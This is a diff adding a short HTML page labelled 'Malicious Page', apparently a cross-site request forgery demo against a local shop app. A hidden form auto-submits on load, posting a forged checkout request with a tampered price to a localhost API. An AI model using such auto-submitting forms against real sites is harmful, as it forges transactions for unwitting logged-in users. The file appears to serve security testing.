@@ -1,0 +1,12 @@
+<!doctype html>
+<html>
+  <body>
+    <h3>Malicious Page</h3>
+    <form id="attackForm" action="http://localhost:3000/api/checkout" method="POST">
+      <input type="hidden" name="totalPrice" value="999999"/>
+    </form>
+    <script>
+      document.getElementById("attackForm").submit();
+    </script>
+  </body>
+</html>
